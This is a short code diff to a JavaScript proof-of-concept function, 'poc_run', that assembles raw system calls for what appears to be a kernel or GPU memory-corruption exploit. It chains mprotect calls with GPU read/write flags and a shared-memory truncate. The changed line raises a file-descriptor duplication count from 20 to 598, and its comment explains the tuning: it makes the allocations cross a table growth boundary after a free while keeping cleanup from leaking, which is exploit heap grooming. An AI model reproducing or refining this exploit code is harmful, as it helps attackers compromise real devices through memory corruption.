@@ -726,7 +726,10 @@ function poc_run() {
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R], 'mprotectCOW2'));
     calls.push(p756S(74, [P756_P2, P756_VPLEN, P756_PROT_R | P756_PROT_W | P756_PROT_GPU_R | P756_PROT_GPU_W], 'mprotectGPUW2'));
     calls.push(p756S(480, [q.shm2Fd, 0], 'trunc2'));
-    calls.push({ raw: p756DupRaw(t, q.zeroFd, 20), tag: 'd9b' });
+    // d9b=598 (original): after the free at ~fd 5093, these cross the 5120 growth boundary at +27
+    // (growth fires fresh). R9 total 1080+598=1678 = +998 vs original, matched by POST_TOTAL +998
+    // so closeEnabled (cnt === TOTAL_DUPS - fdAlign) stays true and cleanup-close doesn't leak.
+    calls.push({ raw: p756DupRaw(t, q.zeroFd, 598), tag: 'd9b' });
     calls.push(p756E());
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
